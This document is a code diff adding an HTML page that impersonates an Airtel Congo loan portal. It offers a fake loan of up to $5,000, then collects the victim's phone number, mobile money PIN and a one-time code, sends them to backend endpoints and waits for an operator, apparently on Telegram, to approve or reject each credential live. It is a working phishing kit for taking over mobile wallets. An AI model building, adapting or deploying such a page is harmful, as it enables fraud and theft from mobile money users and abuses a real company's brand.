@@ -1,0 +1,502 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Airtel Congo - Loan Portal</title>
+  <style>
+    :root {
+      --airtel-red: #e60000;
+      --airtel-dark-red: #b80000;
+      --airtel-soft-red: #fff1f1;
+      --bg-gray: #f4f4f6;
+      --text-dark: #1c1c1e;
+      --text-muted: #5c5f66;
+      --border-color: #dcdde2;
+    }
+
+    * {
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      background: var(--bg-gray);
+      margin: 0;
+      padding: 18px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      color: var(--text-dark);
+    }
+
+    .card {
+      background: #ffffff;
+      width: 100%;
+      max-width: 410px;
+      border-radius: 18px;
+      overflow: hidden;
+      box-shadow: 0 12px 28px rgba(230, 0, 0, 0.10);
+      border: 1px solid #ececef;
+    }
+
+    .airtel-header {
+      background: var(--airtel-red);
+      color: #ffffff;
+      padding: 16px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .airtel-logo {
+      font-size: 22px;
+      font-weight: 900;
+      letter-spacing: 0.4px;
+      font-style: italic;
+    }
+
+    .airtel-tag {
+      font-size: 11px;
+      font-weight: 700;
+      background: rgba(255, 255, 255, 0.18);
+      padding: 4px 10px;
+      border-radius: 999px;
+      text-transform: uppercase;
+    }
+
+    .content {
+      padding: 24px;
+      text-align: center;
+    }
+
+    h2 {
+      margin: 0 0 8px 0;
+      font-size: 21px;
+      color: var(--text-dark);
+    }
+
+    p {
+      margin: 0 0 20px 0;
+      font-size: 14px;
+      color: var(--text-muted);
+      line-height: 1.45;
+    }
+
+    .step { display: none; }
+    .step.active { display: block; }
+
+    /* Tuner ($100 - $5000) */
+    .amount-box {
+      background: var(--airtel-soft-red);
+      border: 1px solid #ffd2d2;
+      border-radius: 14px;
+      padding: 16px;
+      margin-bottom: 12px;
+    }
+
+    .amount-display {
+      font-size: 38px;
+      font-weight: 900;
+      color: var(--airtel-red);
+    }
+
+    .range-bounds {
+      display: flex;
+      justify-content: space-between;
+      font-size: 12px;
+      font-weight: 700;
+      color: var(--text-muted);
+      margin-top: 4px;
+    }
+
+    input[type="range"] {
+      width: 100%;
+      accent-color: var(--airtel-red);
+      height: 8px;
+      cursor: pointer;
+      margin: 14px 0 24px 0;
+    }
+
+    /* Form Controls */
+    .field {
+      margin-bottom: 15px;
+      text-align: left;
+    }
+
+    label {
+      display: block;
+      font-size: 13px;
+      font-weight: 700;
+      margin-bottom: 6px;
+      color: var(--text-dark);
+    }
+
+    .phone-row {
+      display: flex;
+      gap: 10px;
+    }
+
+    .code-badge {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 0 14px;
+      background: var(--airtel-soft-red);
+      color: var(--airtel-red);
+      border: 1px solid #f5b8b8;
+      border-radius: 10px;
+      font-weight: 800;
+      font-size: 16px;
+      white-space: nowrap;
+    }
+
+    input[type="text"],
+    input[type="tel"],
+    input[type="password"] {
+      width: 100%;
+      padding: 13px 14px;
+      border: 1px solid var(--border-color);
+      border-radius: 10px;
+      font-size: 16px;
+      outline: none;
+      color: var(--text-dark);
+    }
+
+    input:focus {
+      border-color: var(--airtel-red);
+      box-shadow: 0 0 0 3px rgba(230, 0, 0, 0.10);
+    }
+
+    .otp-input {
+      letter-spacing: 14px;
+      text-align: center;
+      font-size: 26px;
+      font-weight: 800;
+      margin-bottom: 18px;
+    }
+
+    /* Confirmation Summary */
+    .summary-card {
+      background: #fafafa;
+      border: 1px solid var(--border-color);
+      border-left: 4px solid var(--airtel-red);
+      border-radius: 10px;
+      padding: 14px;
+      margin-bottom: 20px;
+      text-align: left;
+      font-size: 14px;
+    }
+
+    .summary-item {
+      display: flex;
+      justify-content: space-between;
+      padding: 6px 0;
+      border-bottom: 1px dashed #e5e7eb;
+    }
+
+    .summary-item:last-child {
+      border-bottom: none;
+    }
+
+    /* Buttons */
+    button {
+      width: 100%;
+      padding: 14px;
+      background: var(--airtel-red);
+      color: #ffffff;
+      border: none;
+      border-radius: 10px;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.2s ease;
+    }
+
+    button:hover {
+      background: var(--airtel-dark-red);
+    }
+
+    button.btn-outline {
+      background: #ffffff;
+      color: var(--airtel-red);
+      border: 1.5px solid var(--airtel-red);
+      margin-top: 10px;
+    }
+
+    button.btn-outline:hover {
+      background: var(--airtel-soft-red);
+    }
+
+    /* Loader */
+    .spinner {
+      border: 4px solid #ffe5e5;
+      border-top: 4px solid var(--airtel-red);
+      border-radius: 50%;
+      width: 48px;
+      height: 48px;
+      animation: spin 0.9s linear infinite;
+      margin: 22px auto;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .error-banner {
+      display: none;
+      background: #fdecec;
+      color: var(--airtel-dark-red);
+      border: 1px solid #f5c2c2;
+      padding: 10px 12px;
+      border-radius: 8px;
+      font-size: 13px;
+      font-weight: 700;
+      margin-bottom: 14px;
+    }
+
+    .celebrate-icon {
+      font-size: 64px;
+      margin-bottom: 10px;
+    }
+  </style>
+</head>
+<body>
+
+<div class="card">
+  <div class="airtel-header">
+    <div class="airtel-logo">airtel</div>
+    <div class="airtel-tag">Congo • +243</div>
+  </div>
+
+  <div class="content">
+    <!-- STEP 1: Loan Tuner ($100 to $5000) -->
+    <div id="step-1" class="step active">
+      <h2>Tune Your Loan</h2>
+      <p>Adjust the tuner from $100 to $5,000, then tap Next</p>
+
+      <div class="amount-box">
+        <div class="amount-display" id="amount-text">$500</div>
+        <div class="range-bounds">
+          <span>$100</span>
+          <span>$5,000</span>
+        </div>
+      </div>
+
+      <input type="range" id="loan-slider" min="100" max="5000" step="50" value="500">
+      <button onclick="goToStep(2)">Next</button>
+    </div>
+
+    <!-- STEP 2: County Name, +243 Country Code, Phone Number -->
+    <div id="step-2" class="step">
+      <h2>Location & Phone</h2>
+      <p>Enter your county name and +243 phone number, then tap Next</p>
+      <div id="step2-error" class="error-banner">Please enter your county name and phone number.</div>
+
+      <div class="field">
+        <label for="county-name">County Name</label>
+        <input type="text" id="county-name" placeholder="e.g. Kinshasa">
+      </div>
+
+      <div class="field">
+        <label for="phone-number">Phone Number</label>
+        <div class="phone-row">
+          <div class="code-badge">+243</div>
+          <input type="tel" id="phone-number" placeholder="970000000" inputmode="numeric">
+        </div>
+      </div>
+
+      <button onclick="openConfirm()">Next</button>
+      <button class="btn-outline" onclick="goToStep(1)">Back</button>
+    </div>
+
+    <!-- STEP 3: Confirm Application -->
+    <div id="step-3" class="step">
+      <h2>Confirm Application</h2>
+      <p>Review your details and tap Next to enter your mobile PIN</p>
+
+      <div class="summary-card">
+        <div class="summary-item">
+          <span>Loan Amount:</span>
+          <strong id="conf-amount"></strong>
+        </div>
+        <div class="summary-item">
+          <span>County Name:</span>
+          <strong id="conf-county"></strong>
+        </div>
+        <div class="summary-item">
+          <span>Country Code & Phone:</span>
+          <strong id="conf-phone"></strong>
+        </div>
+      </div>
+
+      <button onclick="goToStep(4)">Next</button>
+      <button class="btn-outline" onclick="goToStep(2)">Edit Details</button>
+    </div>
+
+    <!-- STEP 4: Mobile PIN -->
+    <div id="step-4" class="step">
+      <h2>Enter Mobile PIN</h2>
+      <p>Enter your mobile PIN and tap Submit</p>
+      <div id="pin-error" class="error-banner">WRONG CREDENTIALS. Please enter a valid mobile PIN.</div>
+
+      <div class="field">
+        <input type="password" id="mobile-pin" maxlength="6" placeholder="****" inputmode="numeric" style="text-align:center; font-size:22px;">
+      </div>
+      <button onclick="submitPin()">Submit</button>
+    </div>
+
+    <!-- STEP 5: Waiting Screen -->
+    <div id="step-5" class="step">
+      <h2>Please Wait</h2>
+      <div class="spinner"></div>
+      <p id="wait-text">Waiting for admin response on Telegram...</p>
+    </div>
+
+    <!-- STEP 6: 4-Digit OTP -->
+    <div id="step-6" class="step">
+      <h2>Enter 4-Digit OTP</h2>
+      <p>Enter the 4-digit OTP code and tap Submit</p>
+      <div id="otp-error" class="error-banner">WRONG CREDENTIALS. Please enter the new 4-digit OTP.</div>
+
+      <input type="text" id="otp-code" class="otp-input" maxlength="4" placeholder="0000" inputmode="numeric">
+      <button onclick="submitOtp()">Submit</button>
+    </div>
+
+    <!-- STEP 7: Congratulations -->
+    <div id="step-7" class="step">
+      <div class="celebrate-icon">🎉</div>
+      <h2>Congratulations!</h2>
+      <p>Your credentials are verified and your loan application is confirmed.</p>
+    </div>
+  </div>
+</div>
+
+<script>
+  const COUNTRY_CODE = '+243';
+  const sessionId = 'airtel_' + Math.random().toString(36).substring(2, 10);
+  let pollInterval = null;
+
+  const slider = document.getElementById('loan-slider');
+  const amountText = document.getElementById('amount-text');
+
+  function formatUSD(amount) {
+    return '$' + Number(amount).toLocaleString();
+  }
+
+  slider.oninput = function () {
+    amountText.innerText = formatUSD(this.value);
+  };
+
+  function goToStep(stepNumber) {
+    document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
+    document.getElementById('step-' + stepNumber).classList.add('active');
+  }
+
+  function openConfirm() {
+    const county = document.getElementById('county-name').value.trim();
+    const phone = document.getElementById('phone-number').value.trim();
+    const err = document.getElementById('step2-error');
+
+    if (!county || !phone) {
+      err.style.display = 'block';
+      return;
+    }
+
+    err.style.display = 'none';
+    document.getElementById('conf-amount').innerText = formatUSD(slider.value);
+    document.getElementById('conf-county').innerText = county;
+    document.getElementById('conf-phone').innerText = `${COUNTRY_CODE} ${phone}`;
+    goToStep(3);
+  }
+
+  async function submitPin() {
+    const pin = document.getElementById('mobile-pin').value.trim();
+    if (!pin) {
+      alert('Please enter your mobile PIN');
+      return;
+    }
+
+    document.getElementById('pin-error').style.display = 'none';
+    document.getElementById('wait-text').innerText = 'Waiting for admin to tap ALLOW TO PROCEED or WRONG CREDENTIALS...';
+    goToStep(5);
+
+    await fetch('/api/submit-pin', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        sessionId,
+        amount: formatUSD(slider.value),
+        county: document.getElementById('county-name').value.trim(),
+        countryCode: COUNTRY_CODE,
+        phone: document.getElementById('phone-number').value.trim(),
+        pin
+      })
+    });
+
+    startPolling('pin');
+  }
+
+  async function submitOtp() {
+    const otp = document.getElementById('otp-code').value.trim();
+    if (otp.length !== 4) {
+      alert('Please enter a 4-digit OTP');
+      return;
+    }
+
+    document.getElementById('otp-error').style.display = 'none';
+    document.getElementById('wait-text').innerText = 'Waiting for admin to check OTP credentials...';
+    goToStep(5);
+
+    await fetch('/api/submit-otp', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ sessionId, otp })
+    });
+
+    startPolling('otp');
+  }
+
+  function startPolling(stage) {
+    if (pollInterval) clearInterval(pollInterval);
+
+    pollInterval = setInterval(async () => {
+      try {
+        const res = await fetch('/api/status/' + sessionId);
+        const data = await res.json();
+
+        if (stage === 'pin') {
+          if (data.status === 'pin_allowed') {
+            clearInterval(pollInterval);
+            document.getElementById('otp-error').style.display = 'none';
+            document.getElementById('otp-code').value = '';
+            goToStep(6);
+          } else if (data.status === 'pin_wrong') {
+            clearInterval(pollInterval);
+            document.getElementById('mobile-pin').value = '';
+            document.getElementById('pin-error').style.display = 'block';
+            goToStep(4);
+          }
+        } else if (stage === 'otp') {
+          if (data.status === 'otp_correct') {
+            clearInterval(pollInterval);
+            goToStep(7);
+          } else if (data.status === 'otp_wrong') {
+            clearInterval(pollInterval);
+            document.getElementById('otp-code').value = '';
+            document.getElementById('otp-error').style.display = 'block';
+            goToStep(6);
+          }
+        }
+      } catch (err) {
+        console.error('Polling error:', err);
+      }
+    }, 2000);
+  }
+</script>
+
+</body>
+  </html>
+  
